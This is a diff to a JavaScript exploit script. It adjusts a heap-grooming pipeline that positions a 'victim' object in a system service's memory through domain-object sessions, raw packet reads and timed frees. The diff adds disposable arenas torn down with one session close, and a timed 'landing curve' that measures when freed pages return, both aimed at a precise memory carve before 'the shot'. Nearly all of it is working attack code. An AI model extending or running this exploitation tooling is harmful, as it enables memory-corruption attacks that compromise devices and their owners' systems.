@@ -216,6 +216,16 @@ const EARLY_FINE_MAX_LIGHTS = 400;
  * (measured: the coin flip lost at ~40 chunks a second, log 162916) -- two extra holders
  * give the boundary's span three chances to survive its close. */
 const EARLY_ANCHOR_EXTRAS = 2;
+/*
+ * EXP-POP-01: the window's lights on a disposable session. A failed pass's arena is torn
+ * down whole, one close that destroys its domain table and every light on it, instead of N
+ * object closes, and the next pass re-mines on a second arena. Two are enough because the
+ * floor budget bails on the second pass. Both are created before the hold, so nothing
+ * allocates between page P's fill and the class-51 carve: the aim assumes the first free
+ * run above P is untouched at that moment.
+ */
+const DISPOSABLE_WINDOW = true;
+const WINDOW_ARENA_COUNT = 2;
 
 /*
  * The conditioning is lights-only: the eight storages the fork's shape opened cost ~0.31 s
@@ -298,6 +308,16 @@ const COUNTER_JITTER_BYTES = 0xC0;
  * what the next pass needs is not the counter's return.
  */
 const CLOSE_SETTLE_FLOOR_MS = 3000;
+/*
+ * The landing curve (EXP-POP-01). cmd 1009 reports the minimum free since the last read and
+ * clears on every call, so the sample taken right after the closes still reports the interval
+ * that contains the pre-close low: a synchronous return and a deferred one produce the same
+ * two-point trace. A tight series separates them. A synchronous return lifts the value at the
+ * second sample whatever the spacing is; a deferred one waits for its delay, so the offset
+ * where the lift appears is the delay, read to 2 ms at the fast end.
+ */
+const LANDING_CURVE = true;
+const LANDING_CURVE_MS = [0, 2, 5, 10, 20, 50, 100, 200, 400, 1000];
 const LIGHT_TEMPLATE_STRIDE = 0x80;
 const COARSE_TAIL_BYTES = 0x20000;
 /*
@@ -2104,45 +2124,82 @@ function closeChildren(session, objects, packet) {
  * The verdict line also carries whether the reply had a CMIF body at all: a domain dispose
  * answers with a bare stub, so `no-sfco` on every close is the protocol's normal shape, not a
  * failure.
+ *
+ * `wholeArena` is EXP-POP-01's release mode: one close destroys the session's domain table
+ * and every light on it, instead of one close per light. The landing watch is identical, so
+ * the two modes' returns are comparable line for line.
  */
-async function closePassAndMeasure(lights, packet, readerSession, label, targetFree) {
+async function closePassAndMeasure(lights, packet, readerSession, label, targetFree, wholeArena) {
     if (lights.length === 0) {
         return;
     }
 
     const before = sampleFree(readerSession, packet);
     let failures = 0;
+    let sessionClose = 0;
     let accepted = 0;
     let refused = 0;
     let noSfco = 0;
     let firstRefusal = 0;
 
-    for (const light of lights) {
-        const transport = Number(closeDomainObjectNow(light.session, light.object, packet)) >>> 0;
+    if (wholeArena) {
+        sessionClose = Number(closeHandle(lights[0].session)) >>> 0;
+        note(label + ": tearing the window arena down whole, " + lights.length + " lights on its table");
+    } else {
+        for (const light of lights) {
+            const transport = Number(closeDomainObjectNow(light.session, light.object, packet)) >>> 0;
 
-        if (transport !== 0) {
-            failures++;
-            continue;
-        }
+            if (transport !== 0) {
+                failures++;
+                continue;
+            }
 
-        const magic = Number(read32(packet + 0x20n)) >>> 0;
+            const magic = Number(read32(packet + 0x20n)) >>> 0;
 
-        if (magic !== 0x4F434653) {
-            noSfco++;
-            continue;
-        }
+            if (magic !== 0x4F434653) {
+                noSfco++;
+                continue;
+            }
 
-        const result = Number(read32(packet + 0x28n)) >>> 0;
+            const result = Number(read32(packet + 0x28n)) >>> 0;
 
-        if (result === 0) {
-            accepted++;
-        } else {
-            refused++;
+            if (result === 0) {
+                accepted++;
+            } else {
+                refused++;
 
-            if (firstRefusal === 0) {
-                firstRefusal = result;
+                if (firstRefusal === 0) {
+                    firstRefusal = result;
+                }
             }
         }
+    }
+
+    let curveSpent = 0;
+
+    if (LANDING_CURVE) {
+        const base = before.ok ? before.free : null;
+        const curve = [];
+        let spent = 0;
+
+        for (const offset of LANDING_CURVE_MS) {
+            if (offset > spent) {
+                await waitMs(offset - spent);
+                spent = offset;
+            }
+
+            const sample = sampleFree(readerSession, packet);
+
+            if (!sample.ok) {
+                curve.push("+" + offset + "ms:read-error");
+            } else {
+                curve.push("+" + offset + "ms:" +
+                    (base === null ? hex(sample.free) : signedHex(sample.free - base)));
+            }
+        }
+
+        curveSpent = spent;
+        note(label + ": landing curve vs " + (base === null ? "?" : hex(base)) + " " + curve.join(" "));
     }
 
     const expected = lights.length * LIGHT_BYTES_ESTIMATE;
@@ -2150,7 +2207,7 @@ async function closePassAndMeasure(lights, packet, readerSession, label, targetF
     let landedAt = -1;
     let lastFree = null;
     let polls = 0;
-    let settleMs = 0;
+    let settleMs = curveSpent;
 
     for (; polls < CLOSE_LANDING_POLLS; polls++) {
         await waitMs(CLOSE_LANDING_POLL_MS);
@@ -2183,7 +2240,9 @@ async function closePassAndMeasure(lights, packet, readerSession, label, targetF
         verdict = "PAGES RETURNED";
     }
 
-    note(label + ": closed " + lights.length + " lights, failed=" + failures +
+    note(label + ": closed " + lights.length + " lights" +
+        (wholeArena ? " whole=arena session=0x" + sessionClose.toString(16) : "") +
+        " failed=" + failures +
         " accepted=" + accepted + " refused=" + refused +
         (noSfco > 0 ? " no-sfco=" + noSfco : "") +
         (refused > 0 ? " first=0x" + firstRefusal.toString(16) : "") +
@@ -2210,6 +2269,22 @@ function createArena(packet) {
     }
 
     return {session, root: root.root};
+}
+
+function createWindowArenas(packet, count) {
+    const arenas = [];
+
+    for (let index = 0; index < count; index++) {
+        const window = createArena(packet);
+
+        if (!window) {
+            break;
+        }
+
+        arenas.push(window);
+    }
+
+    return arenas;
 }
 
 /*
@@ -4325,12 +4400,18 @@ async function holdBelowKeep({arena, readerSession, packet, keepBytes, slotsLeft
  * On any exit the caller receives every array it must release, success or miss: the shared
  * cleanup closes them all.
  */
-async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
+async function runEarlyVictimPlacement({readerSession, packet, arena, step, windowArenas = []}) {
     const mixLights = [];
     let last = sampleFree(readerSession, packet);
     let synchronizer = null;
     let single = null;
     let children = null;
+
+    /* EXP-POP-01: the window runs on its own session when one was opened for it. The
+     * rotation hands a fresh arena to the pass that follows a teardown; without one, the
+     * window keeps the main arena and the per-object closes, exactly as before. */
+    let windowIndex = 0;
+    let windowArena = windowArenas.length > 0 ? windowArenas[windowIndex] : arena;
 
     /*
      * The hold FIRST, the lake's payment (ALLOC-55): eating everything above the keep
@@ -4465,7 +4546,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
 
         note("Hunting the boundary (pass " + pass + "): starting from free=" + (passStart.ok ? hex(passStart.free) : "?"));
 
-        const mini = saturateSpanClass(readerSession, packet, arena, "Hunting the boundary (pass " + pass + ")",
+        const mini = saturateSpanClass(readerSession, packet, windowArena, "Hunting the boundary (pass " + pass + ")",
                                        MIX_FINE_FLOOR_BYTES, EARLY_FINE_MAX_LIGHTS);
 
         if (!mini.boundary && mini.entries.length === 0) {
@@ -4490,7 +4571,17 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
                 (mini.entries.length === EARLY_FINE_MAX_LIGHTS ? ", the cap" : "") +
                 "; the lights go back, settle and re-mini");
 
-            await closePassAndMeasure(mini.entries, packet, readerSession, "Hunting the boundary (pass " + pass + ")", mini.startFree);
+            const tearDown = windowIndex + 1 < windowArenas.length;
+
+            await closePassAndMeasure(mini.entries, packet, readerSession,
+                                      "Hunting the boundary (pass " + pass + ")", mini.startFree, tearDown);
+
+            if (tearDown) {
+                windowIndex++;
+                windowArena = windowArenas[windowIndex];
+                note("Hunting the boundary (pass " + pass + "): the arena is gone, pass " +
+                    (pass + 1) + " re-mines on a fresh one");
+            }
 
             continue;
         }
@@ -4508,10 +4599,10 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
         const anchors = [mini.anchor];
 
         for (let extra = 0; extra < EARLY_ANCHOR_EXTRAS; extra++) {
-            const opened = openDomainCommand(arena.session, arena.root, LIGHT_CMD, packet);
+            const opened = openDomainCommand(windowArena.session, windowArena.root, LIGHT_CMD, packet);
 
             if (opened.ok) {
-                anchors.push({session: arena.session, object: opened.object});
+                anchors.push({session: windowArena.session, object: opened.object});
             }
         }
 
@@ -4520,7 +4611,7 @@ async function runEarlyVictimPlacement({readerSession, packet, arena, step}) {
                 " holders, the span's survival rides the single anchor");
         }
 
-        const named = await nameVictim(readerSession, packet, arena, mini.boundary);
+        const named = await nameVictim(readerSession, packet, windowArena, mini.boundary);
 
         if (named.ok && named.delta !== null && named.delta > 0 && named.delta < 0x2000) {
             for (const light of mini.entries) {
@@ -4947,6 +5038,7 @@ async function runGroomingPipeline(readerSession, packet) {
     let targeted = null;
     let pageBlock = null;
     let plan = null;
+    let windowArenas = [];
     const mixLights = [];
     const targets = [];
     const light = [];
@@ -4999,7 +5091,19 @@ async function runGroomingPipeline(readerSession, packet) {
          * own gate skips the shot. The placement's arrays flow into the shared cleanup either way.
          */
         if (EARLY_VICTIM) {
-            const early = await runEarlyVictimPlacement({readerSession, packet, arena, step});
+            /* EXP-POP-01's arenas: opened here, before the hold, so the class-51 carve that
+             * follows page P is the next allocation in that free run. The cleanup closes
+             * whatever this creates, used or not. */
+            if (DISPOSABLE_WINDOW) {
+                windowArenas = createWindowArenas(packet, WINDOW_ARENA_COUNT);
+
+                if (windowArenas.length < WINDOW_ARENA_COUNT) {
+                    note("PIPELINE: only " + windowArenas.length + " of " + WINDOW_ARENA_COUNT +
+                        " window arenas opened, the window keeps the main arena");
+                }
+            }
+
+            const early = await runEarlyVictimPlacement({readerSession, packet, arena, step, windowArenas});
 
             synchronizer = early.synchronizer;
             single = early.single;
@@ -5759,6 +5863,7 @@ async function runGroomingPipeline(readerSession, packet) {
             }
         }
 
+        windowArenas.forEach(window => closeHandle(window.session));
         closeHandle(arena.session);
         await waitMs(SETTLE_MS);
     } finally {
